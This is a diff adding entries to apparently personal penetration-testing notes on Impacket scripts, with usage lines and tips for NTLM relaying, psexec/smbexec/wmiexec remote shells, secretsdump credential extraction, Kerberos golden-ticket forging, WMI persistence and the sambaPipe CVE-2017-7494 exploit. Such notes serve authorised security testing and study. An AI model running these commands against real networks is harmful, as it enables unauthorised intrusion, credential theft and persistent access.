@@ -2,6 +2,10 @@
 
 <https://github.com/SecureAuthCorp/impacket>
 
+[TOC]
+
+
+
 ## atexec
 
 - Executes a command on the target via Task Scheduler Service
@@ -248,3 +252,327 @@ python3 netview.py -target ip domain/username
 python3 netview.py -target ip username 
 ```
 
+## nmapAnswerMachine
+
+- Getting errors when running - come back to 
+
+## ntfs-read
+
+- NTFS read only explorer 
+- Example volumes
+  - `\\.\C`
+  - /dev/disk1
+
+```
+python3 ntfs-read.py -extract EXTRACT volume
+```
+
+## ntlmrelayx
+
+- Relays NTLMv1/v2 hashes
+- Uses a lot of protocols
+  - SMB
+  - MSSQL
+  - LDAP
+  - HTTP
+  - SMTP
+- SMB signing needs to be disabled on the machine you're relaying too
+- Use with other tools, for example
+  - Responder to intercept authentication attempts
+    - `responder.py -I interface -r -d -w`
+  - CrackMapExec to generate a list of targets
+    - `cme smb iprange --gen-relay-list targets`
+
+```
+python3 ntlmrelay.py -tf targets -c command 
+```
+
+<https://byt3bl33d3r.github.io/practical-guide-to-ntlm-relaying-in-2017-aka-getting-a-foothold-in-under-5-minutes.html>
+
+## opdump
+
+- binds to the hostname:port and DCERP interface
+- Calles each of the first 256 operation numbers
+- Reports outcome of the call 
+
+```
+python3 opdump.py host port interface version
+```
+
+## ping6
+
+- performs and ICMP6 ping
+- Uses ICMP echo and echo-reply packets 
+
+```
+python3 ping6.py sourceIP destIP
+```
+
+## ping
+
+- ICMP echo ping
+- If host is up get an echo-reploy packet
+- Didn't work with python3 when I tried it 
+
+```
+python ping.py sourceIP destIP
+```
+
+## psexec
+
+- Implementation pf psexec
+- Uses RemComSVc for the shell
+- Can be used with PTH
+
+```
+python3 psexec.py DOMAIN/USER@HOST command
+```
+
+- Use cmd.exe to get a shell rather than execute a single command 
+- Likely to get detected by AV
+
+## raiseChild
+
+- Not working come back to 
+
+## rdp_check
+
+- Checks if an account is valid on the host using RDP
+- Can be used with PTH
+
+```
+python3 rdp_check.py DOMAIN/USER@host 
+```
+
+## registry_read
+
+- parses offline registry hives
+
+```
+python3 registry_read.p	hive enum_values -name name
+```
+
+## reg
+
+- Remote registry manipulation
+- Need to escape \ in the keyName
+- Works with PTH
+
+```
+python3 reg.py Domain/User@host query -keyName key -s
+```
+
+## rpcdump
+
+- Dumps the remote RPC endpoint information
+- Works with PTH
+
+```
+python3 rpcdump.py ipaddress
+```
+
+## sambaPipe
+
+- Exploits CVE-2017-7494
+- Uploads and executes a SO specified via SO paramater 
+
+```
+python3 sambaPipe.py DOMAIN/USER@host -so /path/to/so
+```
+
+## samrdump
+
+- downloads a list of users for the target system
+- works with PTH
+- Can export to a CSV
+
+```
+python samrdump.py DOMAIN/USER@Host
+```
+
+## secretsdump
+
+- dumps secrets from the target
+- Can be used with PTH
+- Can parse offline
+  - -system SYSTEM
+  - -bootkey BOOTKEY
+  - -security SECURITY
+  - -sam SAM
+  - -ntds  NTDS
+- Can specify the exec method when using -use-vss
+  - smbexec
+  - wmiexec
+  - mmcexec
+- Extract only a single user
+  - `-just-dc-user username`
+- Extract only NTDS.DIT data
+  - `just-dc`
+  - `just-dc-ntlm`
+
+```
+python3 secretsdump.py DOMAIN/USER@Host
+```
+
+```
+python3 secretsdump.py -ntds /path/to/offline/ntds.dit -system /path/to/system local
+```
+
+## services
+
+- manipulate services on a host
+  - start
+  - stop
+  - delete
+  - status
+  - config
+  - list
+  - create
+  - change
+- Works with PTH
+
+```
+python3 services.py IEWIN7/IEUSER@192.168.0.112 list
+```
+
+## smbclient
+
+- Lets you list files on an SMB share
+- Upload and download files
+- Create directories
+- Works with PTH
+
+```
+python3 smbclient.py DOMAIN/USER@Host
+```
+
+- Once connected list shares and connect
+
+  - `shares`
+  - `use sharename`
+
+- use ls/cd/pwd etc like with linux
+
+- use put/get to upload/download
+
+  - File is saved to directory you launched script from
+
+  
+
+## smbexec
+
+- Similar to psexec
+- Gives you semi interactive shell
+- Executes commands on the target
+- supports pth
+- You will likely be executing commands as SYSTEM
+
+```
+python3 smbexec.py DOMAIN/USER@IP
+```
+
+## smbrelayx
+
+- performs SMB relay attacks
+- good blog <https://evilenigma.blog/2017/03/19/lateral-movement-with-smbrelayx-py/>
+
+```
+python3 smbrelayx -h victimIP -c command to execute
+```
+
+- Trick victim into performing an SMB action, such as click a  UNC path provided via phishing/soc eng
+
+- Command will then be relayed to victim host
+
+## smbserver
+
+- Creates and SMB server 
+- Need to be run as root 
+- won't enforce auth without
+  - `-username USERNAME`
+  - `-password PASSWORD`
+
+```
+python3 smbserver.py shareName sharePath
+```
+
+## sniffer
+
+- Packet sniffer
+- Needs root to open socket
+- need to specify the protocol 
+  - tcp
+  - udp
+  - icmp
+
+```
+sudo python3 sniffer.py tcp 
+```
+
+## sniff
+
+- Sniffer
+- needs pcapy
+  - `apt-get install python-pcapy`
+- Specify the interface you want to sniff on or use 'any'
+- Need to be root
+
+```
+sudo python sniff.py
+```
+
+
+
+## split
+
+- Splits pcap dump files 
+
+```
+sudo python split.py pcapfile
+```
+
+## ticketer
+
+- Can be used to generate Kerberos golden/silver tickets 
+- Then use it with psexec etc
+
+```
+python ticketer.py -nthash hash -domain-sid sid -domain domain username
+export KRB5CCNAME='username.ccache'
+python psexec.py -k -n DOMAIN/USERNAME@IP cmd
+```
+
+- <https://artkond.com/2016/12/18/pivoting-kerberos/> 
+
+## wmiexec
+
+- Creates a semi interactive shell using WMI
+- Can be used with PTH
+- Need Admin
+- Doesn't install anything on the host so stealthy 
+
+```
+python3 wmiexec.py DOMAIN/Username@host
+```
+
+- can use `put src_file ds_path` and ``get file`
+- To execute commands on the localhost run `! cmd`
+
+## wmipersist
+
+- Persistence method
+- Creates a WMI event ontarget 
+- works with PTH
+
+```
+python3 wmipersist.py DOMAIN/USER@HOST install -name name -vbs VBSfile -timer TIMER
+```
+
+## wmiquery
+
+- Provides a shell for executing WMI Query
+- Works with PTH
+
+```
+python3 wmiquery.py DOMAIN/USER@Host
+```
